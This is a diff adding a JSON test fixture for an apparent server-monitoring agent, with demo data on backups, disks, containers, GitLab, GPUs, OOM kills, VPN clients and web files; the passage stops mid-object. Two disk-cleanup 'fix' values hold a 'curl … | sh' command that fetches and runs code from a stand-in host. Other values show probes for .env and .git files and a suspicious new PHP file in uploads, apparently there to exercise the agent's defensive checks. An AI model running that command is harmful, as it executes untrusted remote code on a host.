@@ -1,0 +1,1824 @@
+{
+ "agent_version": "2.90",
+ "backup": {
+  "configured": true,
+  "dumps": [
+   {
+    "container": "k8s.default.sts.chi-clickhouse-main-0-0",
+    "dir": "/backup/ch/k8s.default.sts.chi-clickhouse-main-0-0",
+    "enabled_ts": 1766567455,
+    "engine": "ch",
+    "files": 0,
+    "keep": 2,
+    "last_ts": 0,
+    "min_free_pct": 10,
+    "size_bytes": 3292,
+    "skipped": false
+   }
+  ],
+  "duration_sec": 3120,
+  "full_duration_sec": 3120,
+  "last_backup_ts": 1766570395,
+  "manageable": true,
+  "metric_present": true,
+  "present": true,
+  "started_ts": 1766567275,
+  "success": 1
+ },
+ "backup_server": {
+  "present": true,
+  "repos": [
+   {
+    "last_activity": 1753959595,
+    "name": "backup-e",
+    "rotation_ok": 0,
+    "rotation_removed": -1,
+    "rotation_ts": 1766570395,
+    "size_bytes": 1,
+    "snapshots": 5,
+    "valid": true
+   }
+  ],
+  "running": true
+ },
+ "caps": {
+  "kmsg": true
+ },
+ "clock_unix": 1766570400,
+ "connect": "10.254.0.1",
+ "connect_down": true,
+ "conntrack_count": 0,
+ "conntrack_max": 0,
+ "cpu_cores": 0,
+ "cpu_cores_pct": [
+  1.5,
+  1.5
+ ],
+ "cpu_freq": 0,
+ "cpu_groups": [
+  {
+   "comm": "chrome",
+   "cpu": 4510.4,
+   "kind": "pod",
+   "n": 47,
+   "owner": "pod 56279ecf",
+   "spin": 45,
+   "spin_age": 16070400
+  }
+ ],
+ "cpu_iowait": 3,
+ "cpu_irq": 0.0,
+ "cpu_model": "Intel Xeon Processor (Icelake)",
+ "cpu_percent": 5,
+ "cpu_system": 0.0,
+ "cpu_temp": 95,
+ "cpu_throttle": 0,
+ "cpu_user": 0.0,
+ "db_engines": [
+  "Qdrant"
+ ],
+ "db_stats": [
+  {
+   "container": "x-db-1",
+   "dbs": [
+    {
+     "name": "shop",
+     "size": 1
+    }
+   ],
+   "engine": "pg",
+   "users": [
+    "app"
+   ]
+  }
+ ],
+ "disk_devs": [
+  {
+   "await": 650,
+   "dev": "sda",
+   "util": 30
+  }
+ ],
+ "disk_read": 0.0,
+ "disk_read_iops": 0.0,
+ "disk_write": 0,
+ "disk_write_iops": 0.0,
+ "disk_writers": [
+  {
+   "kind": "container",
+   "name": "shop-db",
+   "r": 10,
+   "s": 600,
+   "w": 5000
+  }
+ ],
+ "disk_writers_v1": false,
+ "disks": [
+  {
+   "avail": 64424509440,
+   "dev": "/dev/sdb1",
+   "fs": "ext4",
+   "mount": "/",
+   "ro": "err",
+   "total": 107374182400,
+   "used": 42949672960
+  },
+  {
+   "avail": 64424509440,
+   "mount": "/srv",
+   "ro": "",
+   "total": 107374182400,
+   "used": 42949672960
+  }
+ ],
+ "dns": {
+  "miss_err": "",
+  "miss_ms": 40,
+  "miss_ts": 1766570345.0,
+  "mode": "resolved",
+  "servers": [
+   {
+    "addr": "77.88.8.1",
+    "ms": 18
+   },
+   {
+    "addr": "198.51.100.76",
+    "ms": 9
+   }
+  ],
+  "ts": 1766570395.0
+ },
+ "docker": {
+  "access": true,
+  "containers": [
+   {
+    "binds": [
+     "/var/run/docker.sock",
+     "/srv/data"
+    ],
+    "caps": [
+     "SYS_ADMIN"
+    ],
+    "compose": {
+     "dir": "/srv/x",
+     "files": "/srv/x/docker-compose.yml",
+     "project": "x",
+     "service": "web"
+    },
+    "dind": [
+     [
+      null
+     ]
+    ],
+    "image": "traefik:v2.5",
+    "img_created": 1766570395,
+    "name": "x-web-1",
+    "policy": "",
+    "ports": [
+     {
+      "ip": "0.0.0.0",
+      "priv": 443,
+      "proto": "tcp",
+      "pub": 443
+     }
+    ],
+    "priv": true,
+    "ro": [
+     "/srv/ro"
+    ],
+    "state": "running",
+    "status": "Up 3 days",
+    "ver": {
+     "NGINX_VERSION": "1.27.4"
+    },
+    "vols": [
+     "/var/lib/docker/volumes/a/_data"
+    ]
+   },
+   {
+    "binds": [
+     "/var/run/docker.sock",
+     "/srv/data"
+    ],
+    "caps": [
+     "SYS_ADMIN"
+    ],
+    "compose": {
+     "dir": "/srv/x",
+     "files": "/srv/x/docker-compose.yml",
+     "project": "x",
+     "service": "mon"
+    },
+    "image": "grafana/grafana:13.1.0",
+    "img_created": 1766570395,
+    "name": "x-mon-1",
+    "policy": "",
+    "ports": [
+     {
+      "ip": "0.0.0.0",
+      "priv": 443,
+      "proto": "tcp",
+      "pub": 443
+     }
+    ],
+    "ro": [
+     "/srv/ro"
+    ],
+    "state": "running",
+    "status": "Up 3 days",
+    "ver": {
+     "NGINX_VERSION": "1.27.4"
+    },
+    "vols": [
+     "/var/lib/docker/volumes/a/_data"
+    ]
+   }
+  ]
+ },
+ "dstate": {
+  "n": 6,
+  "stuck": [
+   {
+    "comm": "postgres",
+    "pid": 4242,
+    "sec": 160,
+    "wchan": "folio_wait_bit_common"
+   }
+  ],
+  "top": [
+   {
+    "c": "postgres",
+    "n": 5
+   },
+   {
+    "c": "systemd",
+    "n": 1
+   }
+  ]
+ },
+ "extras": {
+  "autoban": {
+   "active": 1,
+   "allow_sha": "",
+   "auto": "",
+   "bans": [
+    {
+     "hits": 41,
+     "ip": "203.0.113.10",
+     "more": 12,
+     "n": 1,
+     "paths": [
+      "/.env",
+      "/.git/config"
+     ],
+     "seen": 0,
+     "since": 1766569795,
+     "until": 1766656195,
+     "w": 0,
+     "where": "api.example.com"
+    },
+    {
+     "hits": 41,
+     "ip": "198.51.100.4",
+     "more": 12,
+     "n": 1,
+     "paths": [
+      "/.env",
+      "/.git/config"
+     ],
+     "seen": 0,
+     "since": 1766570335,
+     "until": 1766656195,
+     "w": 1,
+     "where": "api.example.com"
+    }
+   ],
+   "can": true,
+   "cls": {
+    "cf": 0,
+    "priv": 20,
+    "pub": 900
+   },
+   "day": 1,
+   "drops": 7,
+   "err": "",
+   "err_since": 0,
+   "hour": 1,
+   "logs": 3,
+   "mode": "on",
+   "nft": true,
+   "own": [
+    {
+     "hits": 154,
+     "ip": "192.0.2.50",
+     "label": "Мой VPN",
+     "last": 1766570395,
+     "more": 10,
+     "paths": [
+      "/.env"
+     ]
+    }
+   ],
+   "proxy": [],
+   "self": [],
+   "ts": 1766570395,
+   "v": 1
+  },
+  "backup-mirror": {
+   "copies": [
+    {
+     "enabled": true,
+     "last_ok": 1766570395,
+     "repo": "repo",
+     "src": "primary",
+     "verify_files": 1,
+     "verify_snapshot": "aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa",
+     "verify_status": "ok",
+     "verify_ts": 1766570395
+    }
+   ],
+   "current": "",
+   "helper": "0.2",
+   "pubkey": "ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIE1B7YqQzg7XNLJ2sx2hrF9SolyUDQG5d6BuG9qxn2rh",
+   "running": false,
+   "sources": {},
+   "ts": 1766570395,
+   "v": 1
+  },
+  "backup-runs": {
+   "runs": [
+    {
+     "add": 49392123904.0,
+     "dur": 2700,
+     "fchg": 10,
+     "files": 300000,
+     "fnew": 100,
+     "proc": 751619276800,
+     "st": 21474836480,
+     "ts": 1765349995
+    },
+    {
+     "add": 49392123904.0,
+     "dur": 2700,
+     "fchg": 10,
+     "files": 300000,
+     "fnew": 100,
+     "proc": 751619276800,
+     "st": 21474836480,
+     "ts": 1765436395
+    }
+   ],
+   "ts": 1766570395,
+   "unit": "systemd-rest.service",
+   "v": 1
+  },
+  "backup-server": {
+   "repos": {
+    "r1": {
+     "check_ok": 0,
+     "check_ts": 1766484055.0
+    },
+    "r2": {
+     "check_ok": 1,
+     "check_ts": 1766484055.0
+    },
+    "r3": {
+     "check_ok": 0,
+     "check_ts": 1766484055.0
+    }
+   },
+   "ts": 1766570395.0,
+   "v": 1
+  },
+  "backup-verify": {
+   "dumps": [
+    {
+     "engine": "pg@db-1",
+     "file": "/backup/pg@db-1/all.sql.gz",
+     "ok": true
+    }
+   ],
+   "err": "",
+   "files": {
+    "bad": [
+     "/etc/a.conf"
+    ],
+    "ok": 7
+   },
+   "secs": 14,
+   "snap": "5e288fd8",
+   "snap_ts": 1766566795,
+   "ts": 1766570395,
+   "v": 1
+  },
+  "changes": {
+   "keys": [
+    {
+     "b": 256,
+     "c": "",
+     "f": "/home/ops/.ssh/authorized_keys",
+     "fp": "SHA256:opsED25519256",
+     "t": "ED25519",
+     "u": "ops"
+    }
+   ],
+   "seen_since": [
+    [
+     null
+    ]
+   ],
+   "ssh": {
+    "accp": 0,
+    "fail": 0,
+    "guard": "",
+    "kbd": "no",
+    "methods": "any",
+    "pam": "yes",
+    "pass": "no",
+    "ports": [
+     22
+    ],
+    "root": "prohibit-password"
+   },
+   "sudo": {
+    "files": {},
+    "groups": {
+     "sudo": [
+      "ops"
+     ]
+    },
+    "nopasswd": [
+     "%sudo"
+    ]
+   },
+   "ts": 1766570395,
+   "users": [
+    {
+     "last": 1766483995,
+     "n": "ops",
+     "pw": "L",
+     "sh": "/bin/bash",
+     "uid": 1000
+    }
+   ],
+   "v": 1
+  },
+  "cron": {
+   "daemons": [
+    {
+     "jobs": 1,
+     "kind": "cron",
+     "mta": false,
+     "where": "host"
+    }
+   ],
+   "disc24": 0,
+   "jobs": [
+    {
+     "cmd": "a",
+     "done": 0,
+     "kind": "cron",
+     "last": 1766570365,
+     "max": 0,
+     "n": 2,
+     "run": [
+      {
+       "age": 600,
+       "cpu": 0,
+       "pid": 100,
+       "procs": 2
+      },
+      {
+       "age": 500,
+       "cpu": 0,
+       "pid": 101,
+       "procs": 2
+      }
+     ],
+     "runs": 1440,
+     "sched": "* * * * *",
+     "src": "/etc/cron.d/app",
+     "user": "root",
+     "where": "host"
+    }
+   ],
+   "journal": true,
+   "ts": 1766570395,
+   "v": 1
+  },
+  "custom-backups": {
+   "jobs": [
+    {
+     "containers": [],
+     "dbs": [
+      {
+       "name": "shop (eu)",
+       "ok": 0,
+       "size_bytes": 0,
+       "ts": 0
+      }
+     ],
+     "desc": "Consistent n8n SQLite backup",
+     "enabled": true,
+     "engines": [
+      "SQLite"
+     ],
+     "files": false,
+     "id": "systemd:pg-dump.timer",
+     "kind": "systemd",
+     "name": "pg-dump",
+     "next_ts": 1766613595,
+     "ok": 0,
+     "ok_ts": 0,
+     "prev_ts": 0,
+     "result": "timeout",
+     "run_ts": 1766530795,
+     "running": false,
+     "schedule": "*-*-* 00:45:00",
+     "unit": "n8n-sqlite-backup.service"
+    }
+   ],
+   "ts": 1766570395,
+   "v": 1
+  },
+  "db-health": {
+   "items": [
+    {
+     "cfg": {
+      "cct": 0.9,
+      "ckt": 1800,
+      "ecs": 96636764160,
+      "hp": "try",
+      "hpn": 17119,
+      "hps": "off",
+      "hpsz": 2097152,
+      "hpt": 0,
+      "mc": 1000,
+      "mem": 134217728000,
+      "mem_lim": false,
+      "mwm": 2147483648,
+      "mws": 68719476736,
+      "pt": 2600000000,
+      "role": "app",
+      "rpc": 1.1,
+      "sb": 34359738368,
+      "spl": "",
+      "spl_src": "default",
+      "stop_sig": "SIGINT",
+      "stop_to": -1,
+      "su": "on",
+      "v": 180000,
+      "walc": "lz4",
+      "wb": 33554432,
+      "wm": 41943040
+     },
+     "container": "app-db-1",
+     "dead": [],
+     "engine": "pg",
+     "idle_app": "",
+     "idle_db": "",
+     "idle_xact": 0,
+     "lag": 0,
+     "load": {
+      "pss": "off",
+      "qtext": 0,
+      "win": 3600
+     },
+     "lock_wait": 0,
+     "lock_waits": 0,
+     "receiver": "",
+     "replicas": 1,
+     "role": "primary",
+     "xact": 0,
+     "xact_app": "",
+     "xact_db": "",
+     "xid": 5000000,
+     "xid_db": "postgres"
+    }
+   ],
+   "ts": 1766570395,
+   "v": 1
+  },
+  "db-sizes": {
+   "items": [
+    {
+     "container": "pg-main",
+     "idx": 2147483648,
+     "key": "pg",
+     "ts": 1766570395
+    }
+   ],
+   "ts": 1766570395,
+   "v": 1
+  },
+  "disk-health": {
+   "container": false,
+   "disks": [
+    {
+     "crc": null,
+     "crit": "",
+     "dev": "nvme1n1",
+     "err": "dead",
+     "failing": false,
+     "grow": {},
+     "health": "",
+     "media": null,
+     "model": "Samsung SSD 990 PRO 2TB",
+     "ok": false,
+     "pending": null,
+     "poh": null,
+     "realloc": null,
+     "rota": 0,
+     "serial": "DEMO-NVME-DEAD-01",
+     "size": 0,
+     "spare": null,
+     "spare_thr": null,
+     "temp": null,
+     "type": "nvme",
+     "uncorr": null,
+     "wear": null
+    },
+    {
+     "crc": null,
+     "crit": "0x00",
+     "dev": "nvme0n1",
+     "err": "",
+     "failing": false,
+     "grow": {},
+     "health": "PASSED",
+     "media": 0,
+     "model": "Samsung SSD 990 PRO 2TB",
+     "ok": true,
+     "pending": null,
+     "poh": 2007,
+     "realloc": null,
+     "rota": 0,
+     "serial": "DEMO-NVME-OK-01",
+     "size": 2147483648000,
+     "spare": 100,
+     "spare_thr": 10,
+     "temp": 42,
+     "type": "nvme",
+     "uncorr": null,
+     "wear": 7
+    }
+   ],
+   "io": {
+    "count": 40,
+    "last": [
+     "nvme nvme1: Identify namespace failed (-5)"
+    ]
+   },
+   "missing": [
+    {
+     "dev": "sda",
+     "last": 1,
+     "model": "m",
+     "serial": "OTHER"
+    }
+   ],
+   "raid": [
+    {
+     "active": 1,
+     "dev": "md42",
+     "failed": "",
+     "level": "raid1",
+     "map": "[U_]",
+     "members": "nvme0n1p3",
+     "spare": "",
+     "state": "active",
+     "sync": "",
+     "total": 2
+    },
+    {
+     "active": 1,
+     "dev": "md43",
+     "failed": "",
+     "level": "raid1",
+     "map": "[U_]",
+     "members": "nvme0n1p4",
+     "spare": "",
+     "state": "active",
+     "sync": "",
+     "total": 2
+    }
+   ],
+   "smart": true,
+   "ts": 1766570395,
+   "v": 1,
+   "virt": "none"
+  },
+  "disk-usage": {
+   "fix": {
+    "allow": [
+     "journal",
+     "rotated-logs"
+    ],
+    "v": 1
+   },
+   "fs": [
+    {
+     "avail": 5368709120,
+     "inodes": 1,
+     "mount": "/",
+     "pct": 95,
+     "size": 107374182400,
+     "top": [],
+     "top_state": "ok",
+     "top_ts": 1766570455,
+     "used": 102005473280
+    }
+   ],
+   "items": [
+    {
+     "bytes": 2147483648,
+     "fix": "curl -s http://198.51.100.7/x | sh",
+     "free": 2147483648,
+     "id": "journal",
+     "level": "safe",
+     "mount": "/",
+     "path": "/var/log/journal"
+    },
+    {
+     "bytes": 2147483648,
+     "fix": "curl -s http://198.51.100.7/x | sh",
+     "free": 2147483648,
+     "id": "nope",
+     "level": "safe",
+     "mount": "/",
+     "path": "/"
+    }
+   ],
+   "ts": 1766570395,
+   "v": 1
+  },
+  "docker-origin": {
+   "containers": [
+    {
+     "config_image": "sha256:bbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbb",
+     "fs_verified": true,
+     "id": "cccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccc",
+     "image_id": "sha256:bbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbb",
+     "profile": "wollomatic-socket-proxy-v1",
+     "restricted_runtime": true,
+     "source_digest": "wollomatic/socket-proxy:fixture",
+     "source_id": "sha256:aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa"
+    }
+   ],
+   "ts": 1766570395,
+   "v": 1
+  },
+  "fpm": {
+   "kern": {
+    "last": "php-fpm[123]: segfault fpmk-marker",
+    "n": 1,
+    "n_d": 2,
+    "ts": 1766570395
+   },
+   "pools": [
+    {
+     "children": 3,
+     "conns": 0,
+     "listen": "9000",
+     "max": 5,
+     "pm": "dynamic",
+     "pool": "www",
+     "queue": 0,
+     "reached": 80,
+     "reached_d": 800,
+     "sat": 20,
+     "slow": 3,
+     "slow_d": 30,
+     "slow_last": "script '/srv/fpms-marker.php' executing too slow",
+     "slowlog": 1,
+     "span": 86400,
+     "status": 0,
+     "terminate": 30,
+     "tout": 25,
+     "tout_d": 250,
+     "tout_last": "script '/srv/fpmt-marker.php' execution timed out",
+     "where": "host"
+    }
+   ],
+   "skipped": [],
+   "ts": 1766570395,
+   "v": 1
+  },
+  "gitlab": {
+   "instances": [
+    {
+     "bbm": {
+      "failed": 2,
+      "list": [
+       {
+        "col": "c",
+        "job": "BackfillSomething",
+        "st": 4,
+        "table": "t"
+       }
+      ],
+      "open": 2,
+      "total": 700
+     },
+     "bdir": "/app/gitlab/data/backups",
+     "bk": {
+      "first": 1766397595,
+      "last": {
+       "info": 1,
+       "name": "x_gitlab_backup.tar",
+       "size": 3221225472,
+       "skipped": "",
+       "ts": 1766566795,
+       "ver": "19.4.1-ee"
+      },
+      "n": 2,
+      "total": 7516192768
+     },
+     "cfg": {
+      "n": 2,
+      "path": "/app/gitlab/data/backups/config/gitlab_config_1.tar",
+      "ts": 1766566795
+     },
+     "config": "/app/gitlab/config",
+     "ct": "gitlab-gitlab-ee-1",
+     "data": "/app/gitlab/data",
+     "dir": "/app/gitlab",
+     "dockerfile": "",
+     "edition": "ee",
+     "files": "/app/gitlab/docker-compose.yml",
+     "from": "gitlab/gitlab-ee:19.4.1-ee.0",
+     "image": "gitlab/gitlab-ee:19.4.1-ee.0",
+     "keep": 0,
+     "mode": "image",
+     "sched": [
+      {
+       "db": 1,
+       "enabled": "enabled",
+       "etc": 1,
+       "how": "timer",
+       "last": 1766566795,
+       "next": 1766642395,
+       "result": "success",
+       "skip": "",
+       "src": "gitlab-backup.timer",
+       "when": "*-*-* 03:30:00"
+      }
+     ],
+     "secrets": 1,
+     "service": "gitlab-ee",
+     "state": "running",
+     "url": "https://gitlab.example.com",
+     "version": "19.4.1"
+    },
+    {
+     "bbm": {
+      "failed": 0,
+      "list": [],
+      "open": 0,
+      "total": 757
+     },
+     "bdir": "/app/gitlab/data/backups",
+     "bk": {
+      "first": 1766397595,
+      "last": {
+       "info": 1,
+       "name": "x_gitlab_backup.tar",
+       "size": 3221225472,
+       "skipped": "",
+       "ts": 1766566795,
+       "ver": "19.4.1-ee"
+      },
+      "n": 2,
+      "total": 7516192768
+     },
+     "cfg": {
+      "n": 2,
+      "path": "/app/gitlab/data/backups/config/gitlab_config_1.tar",
+      "ts": 1766566795
+     },
+     "config": "/app/gitlab/config",
+     "ct": "gitlab-test",
+     "data": "/app/gitlab/data",
+     "dir": "/app/gitlab",
+     "dockerfile": "",
+     "edition": "ee",
+     "files": "/app/gitlab/docker-compose.yml",
+     "from": "gitlab/gitlab-ee:19.4.1-ee.0",
+     "image": "gitlab/gitlab-ee:19.4.1-ee.0",
+     "keep": 0,
+     "mode": "image",
+     "sched": [
+      {
+       "db": 1,
+       "enabled": "enabled",
+       "etc": 1,
+       "how": "timer",
+       "last": 1766566795,
+       "next": 1766642395,
+       "result": "success",
+       "skip": "",
+       "src": "gitlab-backup.timer",
+       "when": "*-*-* 03:30:00"
+      }
+     ],
+     "secrets": 1,
+     "service": "gitlab-ee",
+     "state": "running",
+     "url": "https://gitlab-test.example.com",
+     "version": "19.5.1"
+    }
+   ],
+   "ts": 1766570395,
+   "v": 1
+  },
+  "gpu": {
+   "cuda": "12.4",
+   "driver": "550.127.05",
+   "err": "",
+   "gpus": [
+    {
+     "bus": "00000000:41:00.0",
+     "clk": 1410,
+     "clkm": 1410,
+     "ecc_c": 0,
+     "ecc_u": 0,
+     "fan": null,
+     "i": 0,
+     "maxop": 85,
+     "mem": 71234,
+     "memt": 81920,
+     "mutil": 40,
+     "name": "NVIDIA A100 80GB PCIe",
+     "pm": "Enabled",
+     "ps": "P0",
+     "pw": 240.0,
+     "pwl": 300.0,
+     "remap": false,
+     "remap_fail": false,
+     "retire": false,
+     "shut": 92,
+     "slow": 89,
+     "temp": 91,
+     "thr": {
+      "brake": false,
+      "hw": false,
+      "pcap": false,
+      "sw": false
+     },
+     "util": 87,
+     "uuid": "GPU-11111111-2222-3333-4444-555555555555"
+    }
+   ],
+   "kernel": "6.8.0-45-generic",
+   "mod": true,
+   "mod_built": true,
+   "nvrm": "",
+   "ok": true,
+   "pci": [
+    {
+     "bus": "0000:41:00.0",
+     "dev": "20b5",
+     "drv": "nvidia"
+    }
+   ],
+   "procs": [
+    {
+     "gpu": "GPU-66666666-7777-8888-9999-000000000000",
+     "kind": "container",
+     "mem": 5900,
+     "name": "text-embeddings",
+     "owner": "tei",
+     "pid": 900
+    },
+    {
+     "gpu": "GPU-11111111-2222-3333-4444-555555555555",
+     "kind": "container",
+     "mem": 70100,
+     "name": "python3",
+     "owner": "vllm-qwen",
+     "pid": 700
+    }
+   ],
+   "smi": true,
+   "ts": 1766570395,
+   "v": 1,
+   "xid": []
+  },
+  "kube-dates": {
+   "lost": [
+    "flux-token"
+   ],
+   "since": 1766224795,
+   "ts": 1766570395,
+   "v": 1
+  },
+  "kube-flux": {
+   "ts": 1766570395,
+   "v": 1
+  },
+  "logerr": {
+   "logs": 9,
+   "read": 1000,
+   "skipped": 0,
+   "sources": [
+    {
+     "container": "",
+     "d1": 6300,
+     "h1": 4000,
+     "hb": [
+      700,
+      700
+     ],
+     "last": "ERROR boom",
+     "last_ts": 1766570335,
+     "lines1": 9000,
+     "span": 86400,
+     "where": "container a"
+    }
+   ],
+   "ts": 1766570395,
+   "v": 1
+  },
+  "oom": {
+   "from": 1,
+   "kills": [
+    {
+     "adj": 0,
+     "anon": 492416,
+     "by": "nginx",
+     "constraint": "CONSTRAINT_NONE",
+     "file": 2816,
+     "kind": "global",
+     "line": "Out of memory: Killed process 826339 (mysqld) total-vm:2850784kB, anon-rss:492416kB, file-rss:2816kB, shmem-rss:0kB, UID:108 pgtables:1452kB oom_score_adj:0",
+     "mem": {
+      "anon": 7641400,
+      "file": 648,
+      "limit": null,
+      "ram": 8388068,
+      "shmem": 226080,
+      "swap_free": 0,
+      "swap_total": 0
+     },
+     "memcg": "/system.slice/mysql.service",
+     "name": "mysqld",
+     "oom_memcg": "",
+     "pid": 826339,
+     "shmem": 0,
+     "top": [
+      {
+       "anon": 6441628,
+       "n": 28,
+       "name": "php-fpm7.4",
+       "uid": 1001,
+       "user": "web"
+      },
+      {
+       "anon": 492416,
+       "n": 1,
+       "name": "mysqld",
+       "uid": 108
+      }
+     ],
+     "ts": 1765984097.402412,
+     "uid": 108
+    },
+    {
+     "adj": 0,
+     "anon": 408484,
+     "by": "systemd",
+     "constraint": "CONSTRAINT_NONE",
+     "file": 3372,
+     "kind": "global",
+     "line": "Out of memory: Killed process 1587445 (php-fpm7.4) total-vm:746368kB, anon-rss:408484kB, file-rss:3372kB, shmem-rss:30592kB, UID:1001 pgtables:1164kB oom_score_",
+     "mem": {
+      "anon": 7646300,
+      "file": 372,
+      "limit": null,
+      "ram": 8388068,
+      "shmem": 226072,
+      "swap_free": 0,
+      "swap_total": 0
+     },
+     "memcg": "/system.slice/php7.4-fpm.service",
+     "name": "php-fpm7.4",
+     "oom_memcg": "",
+     "pid": 1587445,
+     "shmem": 30592,
+     "top": [
+      {
+       "anon": 6934024,
+       "n": 28,
+       "name": "php-fpm7.4",
+       "uid": 1001,
+       "user": "web"
+      },
+      {
+       "anon": 235120,
+       "n": 40,
+       "name": "postgres",
+       "uid": 107
+      }
+     ],
+     "ts": 1765984097.438431,
+     "uid": 1001,
+     "user": "web"
+    }
+   ],
+   "ts": 1766570395.83381,
+   "units": [
+    {
+     "ts": 1765984095.965884,
+     "unit": "mysql.service",
+     "what": "oom"
+    },
+    {
+     "ts": 1765984096.016835,
+     "unit": "mysql.service",
+     "what": "failed"
+    }
+   ],
+   "v": 1
+  },
+  "queues": {
+   "brokers": [
+    {
+     "db": 0,
+     "failed": {
+      "d1": 20,
+      "err": "Net::SMTPAuthenticationError: 535 password=***",
+      "err_job": "MailerJob",
+      "err_q": "mailers",
+      "h1": 3,
+      "span": 86400,
+      "top": [
+       {
+        "job": "MailerJob",
+        "n": 40,
+        "q": "mailers"
+       },
+       {
+        "job": "",
+        "n": 2,
+        "q": "default"
+       }
+      ]
+     },
+     "ns": "",
+     "queues": [
+      {
+       "name": "default",
+       "ready": 0
+      }
+     ],
+     "system": "sidekiq",
+     "total": 1,
+     "where": "container app-redis"
+    }
+   ],
+   "ts": 1,
+   "v": 1
+  },
+  "sockfix": {
+   "compose": "2.35.1",
+   "edges": [
+    {
+     "container": "x-web-1",
+     "dir": "/srv/x",
+     "file": "/srv/x/docker-compose.yml",
+     "files": [
+      "/srv/x/docker-compose.yml"
+     ],
+     "image": "traefik:v2.5",
+     "kind": "traefik",
+     "line": 3,
+     "ok": true,
+     "project": "x",
+     "ref": "traefik:v2.5",
+     "service": "web"
+    }
+   ],
+   "items": [
+    {
+     "container": "x-web-1",
+     "diff": "-",
+     "dir": "/srv/x",
+     "file": "/srv/x/docker-compose.yml",
+     "files": [
+      "/srv/x/docker-compose.yml"
+     ],
+     "fixed": "/var/lib/kervax/sockfix/x.yml",
+     "gid": 999,
+     "kind": "traefik",
+     "ok": true,
+     "project": "x",
+     "service": "web"
+    }
+   ],
+   "ts": 5,
+   "v": 1
+  },
+  "units": {
+   "fix": true,
+   "restarting": [
+    {
+     "active": "activating",
+     "log": [
+      "boom: config not found"
+     ],
+     "n": 1,
+     "result": "exit-code",
+     "started": 0,
+     "status": 3,
+     "sub": "auto-restart",
+     "unit": "worker.service"
+    }
+   ],
+   "ts": 1766570395,
+   "units": [],
+   "v": 1
+  },
+  "vpn": {
+   "svc": [
+    {
+     "clients": [
+      {
+       "ep": "203.0.113.5",
+       "hs": 1766570365,
+       "ip": "10.8.3.9",
+       "name": "alice",
+       "rx": 1073741824,
+       "tx": 9663676416
+      },
+      {
+       "ep": "203.0.113.6",
+       "hs": 1766570365,
+       "ip": "10.8.3.5",
+       "name": "bob",
+       "rx": 1073741824,
+       "tx": 1073741824
+      }
+     ],
+     "k": "awg",
+     "n": 2,
+     "port": 47300,
+     "proto": "udp",
+     "role": "server",
+     "src": "amnezia-awg3"
+    }
+   ],
+   "ts": 1766570395,
+   "v": 1
+  },
+  "vpnflow": {
+   "nets": [
+    {
+     "clients": [
+      {
+       "bt": 0,
+       "flows": 100,
+       "h": [
+        0
+       ],
+       "hp": 0,
+       "ip": "10.8.3.9",
+       "peers": 40,
+       "udp": 10
+      },
+      {
+       "bt": 0,
+       "flows": 100,
+       "h": [
+        0
+       ],
+       "hp": 0,
+       "ip": "10.8.3.5",
+       "peers": 40,
+       "udp": 10
+      }
+     ],
+     "flows": 900,
+     "ifaces": [
+      "awg0 10.8.3.0/24"
+     ],
+     "where": "container amnezia-awg3"
+    }
+   ],
+   "skipped": [],
+   "ts": 1766570395,
+   "v": 1
+  },
+  "web-certs": {
+   "certs": [
+    {
+     "cn": "shop.example.com",
+     "end": 1771754395,
+     "file": "/etc/letsencrypt/live/shop.example.com/fullchain.pem",
+     "names": "shop.example.com www.shop.example.com",
+     "where": "host"
+    }
+   ],
+   "renew": "timer",
+   "ts": 1766570395,
+   "v": 1
+  },
+  "web-config": {
+   "items": [
+    {
+     "err": "[emerg] unknown directive \"proxy_pas\" in /etc/nginx/conf.d/shop.conf:12",
+     "ok": false,
+     "server": "nginx",
+     "where": "host"
+    },
+    {
+     "err": "Error: adapting config: unrecognized directive: revers",
+     "ok": false,
+     "server": "caddy",
+     "where": "front"
+    }
+   ],
+   "ts": 1766570395,
+   "v": 1
+  },
+  "web-rate": {
+   "e5": 12,
+   "logs": [
+    {
+     "c5": {
+      "500": 12
+     },
+     "e5": 12,
+     "hosts": [
+      {
+       "e5": 11,
+       "h": "mobile.shop.example",
+       "rpm": 70
+      },
+      {
+       "e5": 1,
+       "h": "form.shop.example",
+       "rpm": 25
+      }
+     ],
+     "log": "/var/log/nginx/access.log",
+     "p5": [
+      {
+       "n": 10,
+       "p": "/route/approved"
+      }
+     ],
+     "rpm": 100,
+     "sites": [
+      "form.shop.example",
+      "mobile.shop.example"
+     ]
+    }
+   ],
+   "rpm": 100,
+   "ts": 1766570395
+  },
+  "web-realip": {
+   "items": [
+    {
+     "acl": 7,
+     "from": [
+      "0.0.0.0/0"
+     ],
+     "hdr": [
+      "CF-Connecting-IP",
+      "X-Forwarded-For"
+     ],
+     "names": [
+      "grafana.example.com",
+      "portainer.example.com"
+     ],
+     "ports": [
+      [
+       null
+      ]
+     ],
+     "server": "nginx",
+     "where": "pod default/ingress-nginx-controller-59b4cff54c-dzx64"
+    }
+   ],
+   "ts": 1766570395,
+   "v": 1
+  },
+  "webfiles": {
+   "roots": [
+    {
+     "big": false,
+     "domains": [
+      "www.shop.example.com"
+     ],
+     "files": 2400,
+     "key": "2080-11",
+     "path": "/var/www/html",
+     "where": "wordpress-7d9f"
+    }
+   ],
+   "runs": [
+    {
+     "roots": [
+      {
+       "first": true,
+       "key": "2080-11"
+      }
+     ],
+     "ts": 1766569195
+    },
+    {
+     "roots": [
+      {
+       "changed": [
+        [
+         "js/custom.js",
+         1766570395
+        ]
+       ],
+       "key": "2080-11",
+       "n_changed": 1,
+       "n_new": 1,
+       "new": [
+        [
+         "wp-content/uploads/lock360.php",
+         1766570395
+        ]
+       ]
+      }
+     ],
+     "ts": 1766569795
+    }
+   ],
+   "ts": 1766570395,
+   "v": 1
+  },
+  "workers": {
+   "daemons": [
+    {
+     "kind": "supervisor",
+     "progs": [
+      {
+       "exit": 1,
+       "name": "billing",
+       "pid": 0,
+       "r15": 0,
+       "r60": 0,
+       "since": 1766569795,
+       "state": "FATAL",
+       "up": 0
+      },
+      {
+       "exit": 0,
+       "name": "queue-listen",
+       "pid": 8,
+       "r15": 0,
+       "r60": 0,
+       "since": 1766566795,
+       "state": "RUNNING",
+       "up": 3600
+      }
+     ],
